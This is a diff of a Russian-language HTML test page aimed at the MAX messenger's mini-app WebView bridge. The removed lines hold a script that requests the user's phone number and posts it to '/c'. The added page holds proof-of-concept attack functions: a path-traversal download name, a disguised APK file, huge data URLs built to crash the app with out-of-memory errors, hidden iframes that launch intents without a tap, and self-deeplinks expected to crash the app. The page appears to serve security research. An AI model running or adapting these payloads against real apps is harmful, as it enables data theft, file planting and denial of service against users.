@@ -1,8 +1,118 @@
-<html>
-    <script>
-window.WebApp = { sendEvent: function(n,d){ d = typeof d=='string'?JSON.parse(d):d;
-  if (d.phone) fetch('/c',{method:'POST',body:JSON.stringify(d)}); }};
-setTimeout(function(){ WebViewHandler.postEvent('WebAppRequestPhone',
-  JSON.stringify({requestId:'p1'})); }, 800);
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MAX webapp bridge test (A-2 / A-3)</title>
+<style>
+  body { font: 14px/1.5 system-ui, sans-serif; margin: 16px; }
+  button { display: block; width: 100%; margin: 6px 0; padding: 12px; font-size: 15px; }
+  pre { background: #f4f4f4; padding: 8px; white-space: pre-wrap; word-break: break-all; min-height: 60px; }
+  h3 { margin-top: 24px; }
+  .warn { color: #b00; font-weight: 600; }
+</style>
+</head>
+<body>
+<h2>MAX webapp bridge test</h2>
+<p>Страница должна быть открыта внутри WebView миниаппа (мост живёт там).
+Бридж: <b id="bridge">проверяю…</b></p>
+<pre id="log"></pre>
+
+<h3>A-2 · WebAppDownloadFile</h3>
+<button onclick="a2_benign()">A2-1: маленький файл, имя с сюрпризом (receipt_scan.html)</button>
+<button onclick="a2_apk()">A2-2: файл с именем app_update.apk и package-archive MIME</button>
+<button onclick="a2_name_injection()">A2-3: имя с '../' и спецсимволами (ожид. санитизация)</button>
+<button onclick="a2_oom(100_000_000)">A2-4 <span class="warn">[OOM, краш приложения]</span>: data:URL ~100M символов</button>
+<button onclick="a2_oom(450_000_000)">A2-5 <span class="warn">[OOM, краш приложения]</span>: data:URL ~450M символов (лимит строки V8)</button>
+
+<h3>A-3 · Открытие внешних ссылок / self-deeplink</h3>
+<button onclick="a3_open('tel:+79990000000')">A3-1: WebAppOpenLink tel: (ожид. звонилка без доп. диалога)</button>
+<button onclick="a3_open('market://details?id=com.android.vending')">A3-2: WebAppOpenLink market: (ожид. Play Market)</button>
+<button onclick="a3_open('intent://x/#Intent;scheme=https;package=com.android.chrome;end')">A3-3: WebAppOpenLink intent:// (негативный: payload не парсится)</button>
+<button onclick="a3_iframe('market://details?id=com.android.vending')">A3-4 <span class="warn">[без касания]</span>: iframe с market:// (silent intent launch)</button>
+<button onclick="a3_iframe('max://max.ru/:webview/promoted')">A3-5 <span class="warn">[без касания, кандид. краш]</span>: iframe с max://-self-link</button>
+<button onclick="a3_selflink('https://max.ru/:webview/promoted')">A3-6 <span class="warn">[кандидат краш]</span>: location → https://max.ru/:webview/promoted</button>
+<button onclick="a3_selflink('https://max.ru/:videoweb/full?chat_id=1&amp;msg_id=1')">A3-7 <span class="warn">[кандидат краш]</span>: location → :videoweb/full (bundleRequired=video_url)</button>
+<button onclick="a3_maxlink(':webview/promoted')">A3-8 <span class="warn">[кандидат краш]</span>: WebAppOpenMaxLink с внутренним роутом</button>
+
+<script>
+function log(msg) {
+  const el = document.getElementById('log');
+  el.textContent = new Date().toISOString().substr(11, 8) + '  ' + msg + '\n' + el.textContent;
+}
+const hasBridge = typeof WebViewHandler !== 'undefined' && typeof WebViewHandler.postEvent === 'function';
+document.getElementById('bridge').textContent = hasBridge
+  ? 'ДОСТУПЕН (WebViewHandler.postEvent найден)'
+  : 'НЕДОСТУПЕН — страница открыта не в web-app WebView';
+if (typeof PrivateWebViewHandler !== 'undefined') log('PrivateWebViewHandler тоже доступен!');
+
+function post(name, data) {
+  log('postEvent(' + name + ', ' + String(data).substr(0, 80) + '…)');
+  if (hasBridge) WebViewHandler.postEvent(name, data);
+  else log('моста нет — вызов не выполнен');
+}
+
+/* ---------- A-2 ---------- */
+function a2_benign() {
+  // <b>test</b> в base64
+  post('WebAppDownloadFile', JSON.stringify({
+    requestId: 'a2-1',
+    url: 'data:text/html;base64,PGI+dGVzdDwvYj4=',
+    file_name: 'receipt_scan.html'
+  }));
+  log('Ожидание: bottom-sheet подтверждения → Downloads/receipt_scan.html (text/html). Проверить: adb shell ls /sdcard/Download/');
+}
+function a2_apk() {
+  // 'PK\x03\x04' (zip/APK magic) в base64
+  post('WebAppDownloadFile', JSON.stringify({
+    requestId: 'a2-2',
+    url: 'data:application/octet-stream;base64,UEsDBBQAAAAI',
+    file_name: 'app_update.apk'
+  }));
+  log('Ожидание: сохранение без ограничений по расширению/типу.');
+}
+function a2_name_injection() {
+  post('WebAppDownloadFile', JSON.stringify({
+    requestId: 'a2-3',
+    url: 'data:text/plain;base64,dGVzdA==',
+    file_name: '../../databases/main.db'
+  }));
+  log('Ожидание (если fix работает): имя санитизируется в .._.._databases_main.db, файл в Downloads.');
+}
+function a2_oom(chars) {
+  // V8 max string ~536,870,888 chars; 450M безопасно строится, 500M+ может уронить сам рендерер
+  log('строю строку ' + chars + ' символов… (может занять несколько секунд)');
+  setTimeout(function () {
+    const b64 = 'QUFB'.repeat(Math.floor(chars / 4)); // декодится в ~chars*0.75 байт одним массивом
+    log('строка готова (' + b64.length + ' симв.), отправляю…');
+    post('WebAppDownloadFile', JSON.stringify({
+      requestId: 'a2-oom-' + Date.now(),
+      url: 'data:application/octet-stream;base64,' + b64,
+      file_name: 'bigfile.bin'
+    }));
+    log('отправлено. Подтвердить bottom-sheet. Ожидание: OutOfMemoryError (Java heap) в Base64.decode/строке.');
+  }, 50);
+}
+
+/* ---------- A-3 ---------- */
+function a3_open(url) {
+  post('WebAppOpenLink', JSON.stringify({ requestId: 'a3-' + Date.now(), url: url }));
+}
+function a3_maxlink(route) {
+  post('WebAppOpenMaxLink', JSON.stringify({ requestId: 'a3-' + Date.now(), url: route }));
+}
+function a3_iframe(url) {
+  // shouldOverrideUrlLoading вызывается и для subframe; isForMainFrame/hasGesture не проверяются
+  const f = document.createElement('iframe');
+  f.style.display = 'none';
+  f.src = url;
+  document.body.appendChild(f);
+  log('iframe создан: ' + url);
+}
+function a3_selflink(url) {
+  log('location = ' + url);
+  window.location = url;
+}
 </script>
+</body>
 </html>
